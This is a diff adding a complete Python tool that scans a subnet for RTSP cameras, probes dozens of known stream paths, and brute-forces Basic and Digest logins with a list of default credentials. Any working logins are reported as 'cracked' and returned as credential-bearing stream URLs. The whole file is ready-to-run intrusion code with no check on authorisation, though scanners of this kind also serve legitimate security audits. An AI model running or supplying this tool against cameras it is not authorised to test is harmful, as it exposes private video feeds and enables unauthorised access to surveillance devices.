@@ -1,0 +1,437 @@
+"""
+RTSP Camera Scanner - Multi-method discovery engine
+Maximizes device detection via:
+  1. nmap port scan (fast, reliable)
+  2. Python socket fallback
+  3. Direct RTSP DESCRIBE probing (30+ routes)
+  4. Digest + Basic auth brute-force (18 common credentials)
+"""
+
+import asyncio
+import socket
+import hashlib
+import re
+import base64
+import ipaddress
+import xml.etree.ElementTree as ET
+from typing import Optional
+
+# ──────────────────────────────────────────
+# Ports to scan (covers most cameras)
+# ──────────────────────────────────────────
+DEFAULT_PORTS = [554, 8554, 5554, 1935, 7447, 8080, 10554]
+
+# ──────────────────────────────────────────
+# Common RTSP routes (30+)
+# ──────────────────────────────────────────
+RTSP_ROUTES = [
+    "/",
+    "/live",
+    "/live/main",
+    "/live/sub",
+    "/stream",
+    "/stream1",
+    "/stream2",
+    "/h264",
+    "/h264/ch1/main/av_stream",
+    "/h264/ch01/main/av_stream",
+    "/h264Preview_01_main",
+    "/h264Preview_01_sub",
+    "/Streaming/Channels/101",
+    "/Streaming/Channels/102",
+    "/Streaming/Channels/1",
+    "/cam/realmonitor?channel=1&subtype=0",
+    "/cam/realmonitor?channel=1&subtype=1",
+    "/video1",
+    "/video2",
+    "/0",
+    "/1",
+    "/channel1",
+    "/ch1",
+    "/ch01",
+    "/media/video1",
+    "/mpeg4/media.amp",
+    "/axis-media/media.amp",
+    "/onvif/profile1/media.smp",
+    "/onvif/profile2/media.smp",
+    "/live/ch00_0",
+    "/live/ch01_0",
+    "/play1.sdp",
+    "/play2.sdp",
+    "/MediaInput/h264",
+    "/ipcam_h264.sdp",
+    "/11",
+    "/12",
+]
+
+# ──────────────────────────────────────────
+# Common credentials (default passwords)
+# ──────────────────────────────────────────
+CREDENTIALS = [
+    ("", ""),
+    ("admin", ""),
+    ("admin", "admin"),
+    ("admin", "12345"),
+    ("admin", "123456"),
+    ("admin", "password"),
+    ("admin", "admin123"),
+    ("admin", "1234"),
+    ("admin", "0000"),
+    ("root", ""),
+    ("root", "root"),
+    ("root", "admin"),
+    ("user", "user"),
+    ("guest", "guest"),
+    ("supervisor", "supervisor"),
+    ("service", "service"),
+    ("888888", "888888"),
+    ("666666", "666666"),
+]
+
+# ──────────────────────────────────────────
+# Brand detection from server banner
+# ──────────────────────────────────────────
+BRANDS = {
+    "Hikvision":  ["hikvision", "hikv", "hiloook"],
+    "Dahua":      ["dahua", "dh-"],
+    "Axis":       ["axis"],
+    "Reolink":    ["reolink"],
+    "TP-Link":    ["tplink", "tp-link", "tapo"],
+    "Foscam":     ["foscam"],
+    "Amcrest":    ["amcrest"],
+    "Bosch":      ["bosch"],
+    "Hanwha":     ["hanwha", "samsung"],
+    "Uniview":    ["uniview"],
+    "Vivotek":    ["vivotek"],
+    "Pelco":      ["pelco"],
+    "Mobotix":    ["mobotix"],
+}
+
+def detect_brand(banner: str) -> str:
+    b = banner.lower()
+    for brand, patterns in BRANDS.items():
+        if any(p in b for p in patterns):
+            return brand
+    return "Unknown"
+
+# ──────────────────────────────────────────
+# Auth helpers
+# ──────────────────────────────────────────
+def build_basic_auth(username: str, password: str) -> str:
+    token = base64.b64encode(f"{username}:{password}".encode()).decode()
+    return f"Basic {token}"
+
+def build_digest_auth(method: str, uri: str, username: str,
+                      password: str, www_auth: str) -> Optional[str]:
+    """Compute Digest auth from 401 WWW-Authenticate header."""
+    realm = re.search(r'realm="([^"]*)"', www_auth)
+    nonce = re.search(r'nonce="([^"]*)"', www_auth)
+    if not realm or not nonce:
+        return None
+    r, n = realm.group(1), nonce.group(1)
+    ha1 = hashlib.md5(f"{username}:{r}:{password}".encode()).hexdigest()
+    ha2 = hashlib.md5(f"{method}:{uri}".encode()).hexdigest()
+    resp = hashlib.md5(f"{ha1}:{n}:{ha2}".encode()).hexdigest()
+    return (f'Digest username="{username}", realm="{r}", '
+            f'nonce="{n}", uri="{uri}", response="{resp}"')
+
+# ──────────────────────────────────────────
+# Low-level RTSP DESCRIBE (sync, run in executor)
+# ──────────────────────────────────────────
+def _rtsp_describe_sync(ip: str, port: int, route: str,
+                        auth_header: str = "", timeout: float = 2.0) -> Optional[dict]:
+    url = f"rtsp://{ip}:{port}{route}"
+    req  = f"DESCRIBE {url} RTSP/1.0\r\n"
+    req += f"CSeq: 1\r\n"
+    req += f"User-Agent: LibVLC/3.0.18\r\n"
+    if auth_header:
+        req += f"Authorization: {auth_header}\r\n"
+    req += "Accept: application/sdp\r\n\r\n"
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        s.settimeout(timeout)
+        s.connect((ip, port))
+        s.sendall(req.encode())
+        data = s.recv(4096).decode("utf-8", errors="ignore")
+        s.close()
+        if not data:
+            return None
+        lines   = data.split("\r\n")
+        status  = 0
+        server  = ""
+        www_auth = ""
+        m = re.search(r"RTSP/1\.\d\s+(\d+)", lines[0])
+        if m:
+            status = int(m.group(1))
+        for line in lines:
+            ll = line.lower()
+            if ll.startswith("server:"):
+                server = line.split(":", 1)[1].strip()
+            elif ll.startswith("www-authenticate:"):
+                www_auth = line.split(":", 1)[1].strip()
+        return {"status": status, "server": server, "www_auth": www_auth}
+    except Exception:
+        return None
+
+async def _rtsp_describe(ip, port, route, auth_header="", timeout=2.0):
+    loop = asyncio.get_event_loop()
+    return await loop.run_in_executor(
+        None, _rtsp_describe_sync, ip, port, route, auth_header, timeout
+    )
+
+# ──────────────────────────────────────────
+# Probe one (ip, port) — find routes + crack creds
+# ──────────────────────────────────────────
+async def probe_camera(ip: str, port: int, cb) -> Optional[dict]:
+    cam = {
+        "ip": ip, "port": port,
+        "brand": "Unknown", "server": "",
+        "auth_type": "none",
+        "credentials": None,
+        "routes_found": [],
+        "rtsp_urls": [],
+        "accessible": False,
+    }
+    needs_auth = []  # routes that returned 401/403
+
+    # ── Phase 1: probe all routes without auth (batches of 8) ──
+    for i in range(0, len(RTSP_ROUTES), 8):
+        batch   = RTSP_ROUTES[i:i+8]
+        results = await asyncio.gather(
+            *[_rtsp_describe(ip, port, r) for r in batch],
+            return_exceptions=True
+        )
+        for route, res in zip(batch, results):
+            if not res or isinstance(res, Exception):
+                continue
+            if res["server"] and not cam["server"]:
+                cam["server"] = res["server"]
+                cam["brand"]  = detect_brand(res["server"])
+            code = res["status"]
+            if code == 200:
+                cam["accessible"] = True
+                cam["auth_type"]  = "none"
+                cam["routes_found"].append(route)
+                url = f"rtsp://{ip}:{port}{route}"
+                if url not in cam["rtsp_urls"]:
+                    cam["rtsp_urls"].append(url)
+                await cb({"type": "found",
+                          "msg": f"[OPEN] {ip}:{port}{route} — no auth",
+                          "level": "success"})
+            elif code in (401, 403):
+                if route not in needs_auth:
+                    needs_auth.append(route)
+                    www = res.get("www_auth", "")
+                    if "Digest" in www:
+                        cam["auth_type"] = "digest"
+                    elif cam["auth_type"] == "none":
+                        cam["auth_type"] = "basic"
+
+    if not needs_auth:
+        return cam if (cam["accessible"] or cam["server"]) else None
+
+    # ── Phase 2: credential brute-force ──
+    await cb({"type": "log",
+              "msg": f"[AUTH] {ip}:{port} — trying credentials ({len(needs_auth)} routes)...",
+              "level": "info"})
+
+    top_routes = needs_auth[:5]
+    for username, password in CREDENTIALS:
+        if cam["accessible"]:
+            break
+        for route in top_routes:
+            url = f"rtsp://{ip}:{port}{route}"
+
+            if cam["auth_type"] == "digest":
+                # need nonce — do a bare request first to get 401
+                first = await _rtsp_describe(ip, port, route)
+                if not first:
+                    continue
+                www = first.get("www_auth", "")
+                auth_hdr = build_digest_auth("DESCRIBE", url, username, password, www)
+            else:
+                auth_hdr = build_basic_auth(username, password)
+
+            if not auth_hdr:
+                continue
+
+            res = await _rtsp_describe(ip, port, route, auth_hdr)
+            if res and res["status"] == 200:
+                cam["accessible"]  = True
+                cam["credentials"] = {"username": username, "password": password}
+                cam["routes_found"].append(route)
+                rtsp_url = (f"rtsp://{username}:{password}@{ip}:{port}{route}"
+                            if username else f"rtsp://{ip}:{port}{route}")
+                if rtsp_url not in cam["rtsp_urls"]:
+                    cam["rtsp_urls"].append(rtsp_url)
+                await cb({"type": "found",
+                          "msg": f"[CRACKED] {ip}:{port} — {username or '(empty)'}:{password or '(empty)'}",
+                          "level": "success"})
+                break
+
+    # Return camera even if not cracked — it's still a discovered device
+    cam["routes_found"] = list(set(cam["routes_found"]))
+    return cam
+
+# ──────────────────────────────────────────
+# Main Scanner class
+# ──────────────────────────────────────────
+class RTSPScanner:
+    def __init__(self, subnet: str, ports: list):
+        self.subnet  = subnet
+        self.ports   = ports
+        self.cameras = []
+        self._queue  = asyncio.Queue()
+        self._done   = False
+
+    async def _cb(self, event: dict):
+        await self._queue.put(event)
+
+    async def events(self):
+        """Async generator — yield events as they arrive."""
+        while not self._done or not self._queue.empty():
+            try:
+                ev = await asyncio.wait_for(self._queue.get(), timeout=0.5)
+                yield ev
+            except asyncio.TimeoutError:
+                continue
+
+    async def run(self):
+        try:
+            await self._cb({"type": "log",
+                            "msg": f"[START] Target: {self.subnet}  Ports: {self.ports}",
+                            "level": "info"})
+
+            # Step 1: discover open ports
+            hosts = await self._discover_ports()
+            total = len(hosts)
+
+            await self._cb({"type": "progress", "current": 0, "total": total,
+                            "msg": f"Found {total} open port(s). Probing RTSP..."})
+
+            if total == 0:
+                await self._cb({"type": "log",
+                                "msg": "[DONE] No open RTSP ports found.",
+                                "level": "warning"})
+                return
+
+            # Step 2: probe cameras concurrently (max 20 at a time)
+            sem = asyncio.Semaphore(20)
+            done_count = 0
+
+            async def probe_with_sem(ip, port):
+                nonlocal done_count
+                async with sem:
+                    cam = await probe_camera(ip, port, self._cb)
+                    done_count += 1
+                    if cam:
+                        self.cameras.append(cam)
+                        await self._cb({"type": "result", "camera": cam})
+                    await self._cb({"type": "progress",
+                                    "current": done_count, "total": total,
+                                    "msg": f"Probed {done_count}/{total}"})
+
+            await asyncio.gather(*[probe_with_sem(ip, port) for ip, port in hosts])
+
+            await self._cb({"type": "done",
+                            "msg": f"Scan complete — {len(self.cameras)} device(s) found.",
+                            "level": "success",
+                            "total": len(self.cameras)})
+        except Exception as e:
+            await self._cb({"type": "error", "msg": str(e), "level": "error"})
+        finally:
+            self._done = True
+
+    # ── Port discovery ──────────────────────────────────────────
+    async def _discover_ports(self) -> list:
+        """Try nmap first, fallback to pure-Python scan."""
+        ports_str = ",".join(str(p) for p in self.ports)
+        cmd = ["nmap", "-p", ports_str, "--open", "-T4", "-oX", "-", self.subnet]
+        try:
+            proc = await asyncio.create_subprocess_exec(
+                *cmd,
+                stdout=asyncio.subprocess.PIPE,
+                stderr=asyncio.subprocess.PIPE,
+            )
+            stdout, _ = await proc.communicate()
+            hosts = self._parse_nmap_xml(stdout.decode())
+            await self._cb({"type": "log",
+                            "msg": f"[NMAP] {len(hosts)} open port(s) found.",
+                            "level": "info"})
+            return hosts
+        except Exception as e:
+            await self._cb({"type": "log",
+                            "msg": f"[WARN] nmap unavailable ({e}), using socket scan...",
+                            "level": "warning"})
+            return await self._socket_scan()
+
+    def _parse_nmap_xml(self, xml_str: str) -> list:
+        hosts = []
+        try:
+            root = ET.fromstring(xml_str)
+            for host in root.findall(".//host"):
+                st = host.find(".//status")
+                if st is None or st.get("state") != "up":
+                    continue
+                addr = host.find('.//address[@addrtype="ipv4"]')
+                if addr is None:
+                    continue
+                ip = addr.get("addr")
+                for port_el in host.findall(".//port"):
+                    s = port_el.find("state")
+                    if s is not None and s.get("state") == "open":
+                        hosts.append((ip, int(port_el.get("portid"))))
+        except Exception:
+            pass
+        return hosts
+
+    async def _socket_scan(self) -> list:
+        """Pure-Python socket fallback for when nmap is absent."""
+        network = ipaddress.ip_network(self.subnet, strict=False)
+        ips     = list(network.hosts())
+        hosts   = []
+        total   = len(ips) * len(self.ports)
+        done    = 0
+
+        async def check(ip, port):
+            nonlocal done
+            loop = asyncio.get_event_loop()
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(0.4)
+                r = await loop.run_in_executor(None, lambda: sock.connect_ex((str(ip), port)))
+                sock.close()
+                if r == 0:
+                    return (str(ip), port)
+            except Exception:
+                pass
+            finally:
+                done += 1
+            return None
+
+        sem = asyncio.Semaphore(256)
+
+        async def guarded(ip, port):
+            async with sem:
+                return await check(ip, port)
+
+        tasks = [guarded(ip, p) for ip in ips for p in self.ports]
+        for i in range(0, len(tasks), 512):
+            batch   = tasks[i:i+512]
+            results = await asyncio.gather(*batch, return_exceptions=True)
+            for r in results:
+                if r and not isinstance(r, Exception):
+                    hosts.append(r)
+            pct = min(i + 512, len(tasks))
+            await self._cb({"type": "log",
+                            "msg": f"[SCAN] {pct}/{total} checked, {len(hosts)} open...",
+                            "level": "info"})
+        return hosts
+
+    def to_json(self) -> dict:
+        return {
+            "subnet": self.subnet,
+            "ports_scanned": self.ports,
+            "total_found": len(self.cameras),
+            "cameras": self.cameras,
+        }
